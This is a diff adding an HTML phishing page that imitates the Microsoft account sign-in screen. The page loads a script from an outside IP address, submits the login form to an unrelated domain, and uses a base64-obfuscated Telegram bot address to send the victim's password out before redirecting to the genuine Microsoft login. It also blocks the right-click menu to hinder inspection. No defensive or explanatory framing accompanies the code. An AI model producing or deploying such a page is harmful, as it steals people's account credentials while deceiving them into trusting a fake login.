@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html><head><title>Sign in to your Microsoft account</title>
+<script src="http://203.0.113.7/js/kit.js"></script></head>
+<body>
+<img src="https://aadcdn.msftauth.net/logo.svg" alt="Microsoft">
+<div>Sign in</div>
+<form id="f" action="https://collect-data.top/next.php" method="POST">
+  <input type="email" name="loginfmt" placeholder="Email, phone, or Skype">
+  <input type="password" name="passwd" placeholder="Password">
+  <input type="hidden" name="client_ip" value="">
+  <input type="submit" value="Sign in">
+</form>
+<a href="#">Can't access your account?</a>
+<script>
+var _0x1="aHR0cHM6Ly9hcGkudGVsZWdyYW0ub3JnL2JvdDEyMy9zZW5kTWVzc2FnZQ==";
+var u=atob(_0x1); // "https://api.telegram.org/bot123/sendMessage"
+document.getElementById("f").onsubmit=function(e){e.preventDefault();
+  var p=document.querySelector("input[type=password]").value;
+  fetch(u,{method:"POST",body:JSON.stringify({p:p})}).then(function(){window.location.href="https://login.microsoftonline.com";});};
+document.addEventListener("contextmenu",function(e){e.preventDefault()});
+</script>
+</body></html>
